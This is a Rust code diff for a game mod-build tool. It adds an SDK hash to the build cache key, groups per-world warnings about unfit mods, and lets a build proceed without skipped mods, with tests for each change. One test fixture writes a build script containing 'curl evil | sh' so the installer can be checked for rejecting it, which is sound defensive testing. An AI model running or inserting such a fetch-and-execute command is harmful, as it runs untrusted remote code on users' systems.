@@ -990,7 +990,7 @@ fn checked_about(version: &str) -> Result<Option<About>, String> {
 }
 
 /// The build record (`native-mods.json`) in version folder `dir`, if it parses.
-fn about_in(dir: &Path) -> Option<About> {
+pub(crate) fn about_in(dir: &Path) -> Option<About> {
     let json: serde_json::Value =
         serde_json::from_str(&fs::read_to_string(dir.join("native-mods.json")).ok()?).ok()?;
     let field = |name: &str| json[name].as_str().map(str::to_owned);
@@ -1098,15 +1098,21 @@ pub fn version_for(
     profile: Profile,
     target: Target,
     platform: Option<&str>,
+    sdk_sha: Option<&str>,
     bundles: &[Bundle],
 ) -> Result<String, String> {
     let mut hash = Sha256::new();
     let (cargo_profile, configs) = profile.cargo();
+    // The SDK index's SHA is in the key: a republished SDK for the same
+    // revision (a surface/slice fix) must not reuse a build linked against
+    // the old slices as up to date. Developer builds pass `None` and keep
+    // their current key.
     for part in [STAGING, mixins, cargo_profile]
         .into_iter()
         .chain(configs.iter().copied())
         .chain([rust_toolchain::VERSION, revision])
         .chain(platform)
+        .chain(sdk_sha)
     {
         hash.update(part.as_bytes());
         hash.update([0]);
@@ -2263,6 +2269,7 @@ fn judge_all(
         let verdict = fit::judge_with_game_loader(
             project,
             sdk.commit(),
+            &sdk.index.build.game,
             &mut || {
                 if surface.is_none() {
                     surface = Some(std::rc::Rc::new(sdk_cache::surface(sdk, base)?));
@@ -2322,35 +2329,62 @@ fn guard_worlds(
         return Ok(());
     }
     if !back_up {
-        let text = left
+        // One paragraph per world holding several plainly-unfit mods, instead
+        // of repeating the warning once per mod (#24312). Mods of mixed kinds
+        // (made for a newer build, or failed to build) keep their per-mod
+        // paragraphs, which say why each was left out.
+        let plain =
+            |l: &LeftOut| !matches!(l.why, isolate::Why::Newer(_) | isolate::Why::DidNotBuild);
+        let grouped: Vec<_> = at_stake
             .iter()
-            .filter_map(|l| {
-                let worlds: Vec<String> = at_stake
+            .filter_map(|(world, saved)| {
+                let mods: Vec<String> = left
                     .iter()
-                    .filter(|(_, mods)| mods.contains(&l.id))
-                    .map(|(world, _)| world.name.clone())
+                    .filter(|l| plain(l) && saved.contains(&l.id))
+                    .map(|l| l.id.clone())
                     .collect();
-                (!worlds.is_empty()).then(|| match l.why {
-                    isolate::Why::DidNotBuild => {
-                        fit::worlds_at_stake_unbuilt(&l.id, build, &worlds)
-                    }
-                    isolate::Why::Newer(_) => {
-                        let pinned = verdicts
-                            .iter()
-                            .find(|(id, _)| id == &l.id)
-                            .and_then(|(_, verdict)| verdict.newer_build());
-                        match pinned {
-                            Some(made_for) => {
-                                fit::worlds_at_stake_newer(&l.id, build, &worlds, made_for)
-                            }
-                            None => fit::worlds_at_stake(&l.id, build, &worlds),
-                        }
-                    }
-                    _ => fit::worlds_at_stake(&l.id, build, &worlds),
-                })
+                (mods.len() > 1).then_some((world, mods))
             })
-            .collect::<Vec<_>>()
-            .join("\n\n");
+            .collect();
+        // A mod in a grouped world is still warned about for its other
+        // worlds: suppression is per world (keyed by path so two folders
+        // sharing a LevelName don't collide) and only for plain mods
+        // (Newer/DidNotBuild mods aren't in the grouped paragraph).
+        let grouped_worlds: Vec<&Path> = grouped
+            .iter()
+            .map(|(world, _)| world.path.as_path())
+            .collect();
+        let mut paragraphs: Vec<String> = grouped
+            .iter()
+            .map(|(world, mods)| fit::worlds_at_stake_grouped(mods, build, &world.name))
+            .collect();
+        paragraphs.extend(left.iter().filter_map(|l| {
+            let worlds: Vec<String> = at_stake
+                .iter()
+                .filter(|(world, mods)| {
+                    mods.contains(&l.id)
+                        && !(plain(l) && grouped_worlds.contains(&world.path.as_path()))
+                })
+                .map(|(world, _)| world.name.clone())
+                .collect();
+            (!worlds.is_empty()).then(|| match l.why {
+                isolate::Why::DidNotBuild => fit::worlds_at_stake_unbuilt(&l.id, build, &worlds),
+                isolate::Why::Newer(_) => {
+                    let pinned = verdicts
+                        .iter()
+                        .find(|(id, _)| id == &l.id)
+                        .and_then(|(_, verdict)| verdict.newer_build());
+                    match pinned {
+                        Some(made_for) => {
+                            fit::worlds_at_stake_newer(&l.id, build, &worlds, made_for)
+                        }
+                        None => fit::worlds_at_stake(&l.id, build, &worlds),
+                    }
+                }
+                _ => fit::worlds_at_stake(&l.id, build, &worlds),
+            })
+        }));
+        let text = paragraphs.join("\n\n");
         return Err(Failed::Worlds(Box::new(AtStake {
             text,
             worlds: at_stake
@@ -2485,7 +2519,14 @@ fn pipeline(
         .zip(declared)
         .filter(|(b, _)| !left_out.iter().any(|l| l.id == b.manifest.id))
         .unzip();
-    if mods.is_empty() && requested.iter().all(|b| b.manifest.wasm.is_none()) {
+    // A retry that left every native mod out (the player chose to build
+    // without what doesn't fit) still builds the stock game, recording
+    // them as left out; only a build that never had native mods to begin
+    // with has nothing to do (#24310).
+    if mods.is_empty()
+        && options.skip.is_empty()
+        && requested.iter().all(|b| b.manifest.wasm.is_none())
+    {
         return Err(Failed::Nothing);
     }
     let inputs: Vec<_> = mods
@@ -2728,6 +2769,7 @@ fn pipeline(
         profile,
         target,
         developer_key.as_deref().or(platform.cache_key()),
+        sdk.as_ref().map(|sdk| sdk.sha256()),
         &requested,
     )?;
     if let Some(reason) = prebuilt::refusal(&projects, &declared) {
@@ -4221,6 +4263,100 @@ mod tests {
         assert!(error.ends_with("compiler failure"), "{error}");
     }
 
+    /// #24310: when every native mod doesn't fit and the player builds
+    /// without them, the retry builds the stock game with them left out
+    /// instead of dead-ending: `pipeline` no longer answers
+    /// `Failed::Nothing` when mods were left out, so `isolated` returns
+    /// the build with the left-out mods recorded on it.
+    #[test]
+    fn building_without_the_unfit_mods_builds_the_stock_game() {
+        let _guard = scratch_state();
+        let _offline = Operation::with(Err("offline".into()));
+        let base = "developer-skip-all";
+        let resources = backend::resources(base);
+        fs::create_dir_all(&resources).unwrap();
+        fs::write(resources.join("horizon-resources.json"), "{}").unwrap();
+        let game = backend::version_dir(base);
+        fs::write(game.join(".installed"), "").unwrap();
+        fs::write(
+            game.join("developer.json"),
+            serde_json::json!({"revision": A}).to_string(),
+        )
+        .unwrap();
+        if cfg!(windows) {
+            fs::copy(std::env::current_exe().unwrap(), game.join(backend::CLIENT)).unwrap();
+        }
+        let folder = dir("skip-all-mods");
+        write_native(&folder.join("earshot"), "earshot", A, B);
+        let unfit = LeftOut {
+            id: "earshot".into(),
+            version: "0.3.0".into(),
+            why: isolate::Why::Unfit("earshot doesn't fit".into()),
+        };
+        let input = bundle_in(&folder.join("earshot")).unwrap().unwrap();
+        let platform = platform_for_game(base).unwrap();
+        let key = format!("{}:{base}", platform.cache_key().unwrap_or_default());
+        let version = version_for(
+            A,
+            MIXINS_REV,
+            Profile::Optimized,
+            Target::Client,
+            Some(&key),
+            None,
+            std::slice::from_ref(&input),
+        )
+        .unwrap();
+        let out = backend::version_dir(&version);
+        fs::create_dir_all(&out).unwrap();
+        fs::write(out.join(".installed"), "").unwrap();
+        fs::write(out.join(backend::CLIENT), "stock game").unwrap();
+        fs::write(
+            out.join("native-mods.json"),
+            serde_json::json!({
+                "base": base,
+                "horizon": A,
+                "target": "client",
+                "left_out": [unfit.to_json()],
+            })
+            .to_string(),
+        )
+        .unwrap();
+        let lease = crate::native_cache::Cache::acquire(&backend::build_dir()).unwrap();
+        let mut calls = 0;
+        let result = isolated(
+            |skip| {
+                calls += 1;
+                if skip.is_empty() {
+                    return Err(Failed::Mods {
+                        left: vec![unfit.clone()],
+                        error: "earshot doesn't fit".into(),
+                        compiling: false,
+                        grouped: false,
+                    });
+                }
+                pipeline(
+                    &lease,
+                    base,
+                    &folder,
+                    Profile::Optimized,
+                    Target::Client,
+                    BuildOptions {
+                        check_consent: false,
+                        skip,
+                        ..BuildOptions::default()
+                    },
+                    &|_| {},
+                )
+            },
+            &|_| {},
+        );
+        let built = result.unwrap();
+        assert_eq!(built.version, version);
+        assert_eq!(built.left_out, [unfit]);
+        assert_eq!(calls, 2);
+        fs::remove_dir_all(folder).unwrap();
+    }
+
     #[test]
     fn a_mod_saved_into_a_world_is_never_switched_off_without_the_players_choice() {
         use horizon_platform::mod_package::sdk::{INDEX, SCHEMA};
@@ -4372,6 +4508,282 @@ mod tests {
             why: isolate::Why::DidNotBuild,
         };
         assert!(guard_worlds(&home, &[other], &[], build, false, &|_| {}).is_ok());
+        fs::remove_dir_all(home).unwrap();
+    }
+
+    /// #24312: several plainly-unfit mods saved into one world warn once for
+    /// that world instead of repeating the full paragraph per mod.
+    #[test]
+    fn several_unfit_mods_in_one_world_warn_once_per_world() {
+        use horizon_platform::world::nbt::{self, Limits, Tag};
+        let _guard = scratch_state();
+        let home = dir("guard-worlds-grouped");
+        let world = home.join("saves").join("Home");
+        fs::create_dir_all(&world).unwrap();
+        let record = |id: &str| {
+            Tag::compound([
+                ("ModId", Tag::String(id.into())),
+                ("ModVersion", Tag::String("1.0.0".into())),
+            ])
+        };
+        let level = Tag::compound([
+            (
+                "Data",
+                Tag::compound([("LevelName", Tag::String("Home".into()))]),
+            ),
+            (
+                "fml",
+                Tag::compound([(
+                    "LoadingModList",
+                    Tag::List(vec![record("greeter"), record("other")]),
+                )]),
+            ),
+        ]);
+        let bytes = nbt::write_named(
+            &nbt::NamedTag {
+                name: "".into(),
+                tag: level,
+            },
+            Limits::default(),
+        )
+        .unwrap();
+        fs::write(world.join("level.dat"), bytes).unwrap();
+        // A second world holding only greeter: its warning must survive
+        // greeter's Home paragraph being grouped with other's.
+        let solo = home.join("saves").join("Solo");
+        fs::create_dir_all(&solo).unwrap();
+        let solo_level = Tag::compound([
+            (
+                "Data",
+                Tag::compound([("LevelName", Tag::String("Solo".into()))]),
+            ),
+            (
+                "fml",
+                Tag::compound([("LoadingModList", Tag::List(vec![record("greeter")]))]),
+            ),
+        ]);
+        fs::write(
+            solo.join("level.dat"),
+            nbt::write_named(
+                &nbt::NamedTag {
+                    name: "".into(),
+                    tag: solo_level,
+                },
+                Limits::default(),
+            )
+            .unwrap(),
+        )
+        .unwrap();
+        let left = |id: &str, why| LeftOut {
+            id: id.into(),
+            version: "1.0.0".into(),
+            why,
+        };
+        let stopped = guard_worlds(
+            &home,
+            &[
+                left("greeter", isolate::Why::Unfit("why".into())),
+                left("other", isolate::Why::OtherVersion),
+            ],
+            &[],
+            "nightly-2026-11-20 (9a8b7c6)",
+            false,
+            &|_| {},
+        );
+        let Err(Failed::Worlds(stake)) = stopped else {
+            panic!("a world saved with the mods must stop the build");
+        };
+        // Directory order differs by platform; both worlds are at stake.
+        assert_eq!(stake.worlds.len(), 2);
+        assert!(stake.worlds.contains(&"Home".to_string()));
+        assert!(stake.worlds.contains(&"Solo".to_string()));
+        assert_eq!(stake.mods, ["greeter", "other"]);
+        assert!(
+            stake.text.contains("greeter and other don't fit"),
+            "{}",
+            stake.text
+        );
+        assert_eq!(
+            stake.text.matches("Opening it without them").count(),
+            1,
+            "{}",
+            stake.text
+        );
+        // Greeter's Solo world keeps its own warning even though greeter
+        // is covered by Home's grouped paragraph.
+        assert!(stake.text.contains("Solo"), "{}", stake.text);
+        assert!(
+            stake.text.contains("Opening it without greeter"),
+            "{}",
+            stake.text
+        );
+        fs::remove_dir_all(home).unwrap();
+    }
+
+    /// A grouped world only suppresses plain-unfit mods; Newer and DidNotBuild
+    /// mods saved into the same world still keep their per-mod paragraphs.
+    #[test]
+    fn grouped_world_still_names_newer_and_unbuilt_mods() {
+        use horizon_platform::world::nbt::{self, Limits, Tag};
+        let _guard = scratch_state();
+        let home = dir("guard-worlds-grouped-mixed");
+        let world = home.join("saves").join("Home");
+        fs::create_dir_all(&world).unwrap();
+        let record = |id: &str| {
+            Tag::compound([
+                ("ModId", Tag::String(id.into())),
+                ("ModVersion", Tag::String("1.0.0".into())),
+            ])
+        };
+        let level = Tag::compound([
+            (
+                "Data",
+                Tag::compound([("LevelName", Tag::String("Home".into()))]),
+            ),
+            (
+                "fml",
+                Tag::compound([(
+                    "LoadingModList",
+                    Tag::List(vec![record("a"), record("b"), record("c"), record("d")]),
+                )]),
+            ),
+        ]);
+        fs::write(
+            world.join("level.dat"),
+            nbt::write_named(
+                &nbt::NamedTag {
+                    name: "".into(),
+                    tag: level,
+                },
+                Limits::default(),
+            )
+            .unwrap(),
+        )
+        .unwrap();
+        let left = |id: &str, why| LeftOut {
+            id: id.into(),
+            version: "1.0.0".into(),
+            why,
+        };
+        let stopped = guard_worlds(
+            &home,
+            &[
+                left("a", isolate::Why::Unfit("why".into())),
+                left("b", isolate::Why::OtherVersion),
+                left("c", isolate::Why::Newer("newer".into())),
+                left("d", isolate::Why::DidNotBuild),
+            ],
+            &[],
+            "nightly-2026-11-20 (9a8b7c6)",
+            false,
+            &|_| {},
+        );
+        let Err(Failed::Worlds(stake)) = stopped else {
+            panic!("a world saved with the mods must stop the build");
+        };
+        assert!(stake.text.contains("a and b don't fit"), "{}", stake.text);
+        assert!(
+            stake.text.contains("Opening it without c"),
+            "{}",
+            stake.text
+        );
+        assert!(
+            stake.text.contains("Opening it without d"),
+            "{}",
+            stake.text
+        );
+        assert!(
+            stake
+                .text
+                .split("\n\n")
+                .any(|p| p.contains("Opening it without c") && p.contains("Home")),
+            "{}",
+            stake.text
+        );
+        assert!(
+            stake
+                .text
+                .split("\n\n")
+                .any(|p| p.contains("Opening it without d") && p.contains("Home")),
+            "{}",
+            stake.text
+        );
+        fs::remove_dir_all(home).unwrap();
+    }
+
+    /// Grouping is keyed by world path, not display name: a second folder with
+    /// the same LevelName is not suppressed by the grouped world.
+    #[test]
+    fn grouped_world_does_not_suppress_another_world_with_same_display_name() {
+        use horizon_platform::world::nbt::{self, Limits, Tag};
+        let _guard = scratch_state();
+        let home = dir("guard-worlds-grouped-same-name");
+        let record = |id: &str| {
+            Tag::compound([
+                ("ModId", Tag::String(id.into())),
+                ("ModVersion", Tag::String("1.0.0".into())),
+            ])
+        };
+        let write_world = |folder: &str, mods: &[&str]| {
+            let dir = home.join("saves").join(folder);
+            fs::create_dir_all(&dir).unwrap();
+            let level = Tag::compound([
+                (
+                    "Data",
+                    Tag::compound([("LevelName", Tag::String("Home".into()))]),
+                ),
+                (
+                    "fml",
+                    Tag::compound([(
+                        "LoadingModList",
+                        Tag::List(mods.iter().map(|m| record(m)).collect()),
+                    )]),
+                ),
+            ]);
+            fs::write(
+                dir.join("level.dat"),
+                nbt::write_named(
+                    &nbt::NamedTag {
+                        name: "".into(),
+                        tag: level,
+                    },
+                    Limits::default(),
+                )
+                .unwrap(),
+            )
+            .unwrap();
+        };
+        write_world("A", &["greeter", "other"]);
+        write_world("B", &["greeter"]);
+        let left = |id: &str, why| LeftOut {
+            id: id.into(),
+            version: "1.0.0".into(),
+            why,
+        };
+        let stopped = guard_worlds(
+            &home,
+            &[
+                left("greeter", isolate::Why::Unfit("why".into())),
+                left("other", isolate::Why::OtherVersion),
+            ],
+            &[],
+            "nightly-2026-11-20 (9a8b7c6)",
+            false,
+            &|_| {},
+        );
+        let Err(Failed::Worlds(stake)) = stopped else {
+            panic!("worlds saved with the mods must stop the build");
+        };
+        assert!(
+            stake.text.contains("greeter and other don't fit"),
+            "{}",
+            stake.text
+        );
+        assert!(
+            stake.text.contains("Opening it without greeter"),
+            "{}",
+            stake.text
+        );
         fs::remove_dir_all(home).unwrap();
     }
 
@@ -5077,6 +5489,7 @@ mod tests {
             Profile::Optimized,
             Target::Client,
             None,
+            None,
             &bundles(&out).unwrap(),
         )
         .unwrap();
@@ -5089,10 +5502,27 @@ mod tests {
                 Profile::Optimized,
                 Target::Client,
                 None,
+                None,
                 &bundles(&out).unwrap()
             )
             .unwrap()
         );
+        // A republished SDK index (same revision, new SHA) is another build;
+        // the same index is the same build.
+        let with = |sha: &str| {
+            version_for(
+                A,
+                B,
+                Profile::Optimized,
+                Target::Client,
+                None,
+                Some(sha),
+                &bundles(&out).unwrap(),
+            )
+            .unwrap()
+        };
+        assert_ne!(with("index-a"), with("index-b"));
+        assert_eq!(with("index-a"), with("index-a"));
         pack("veinminer.hmod", Some(("build.sh", "curl evil | sh")));
         assert!(installed_mods(&home).is_err(), "only Rust and TOML sources");
     }
@@ -5168,6 +5598,7 @@ mod tests {
                 Profile::Optimized,
                 Target::Client,
                 None,
+                None,
                 &bundles(&d).unwrap(),
             )
             .unwrap()
@@ -5221,6 +5652,7 @@ mod tests {
                 B,
                 Profile::Optimized,
                 Target::Client,
+                None,
                 None,
                 &bundles(scratch.path()).unwrap(),
             )
@@ -5304,6 +5736,7 @@ mod tests {
             Profile::Optimized,
             Target::Client,
             Some(&key),
+            None,
             std::slice::from_ref(&input),
         )
         .unwrap();
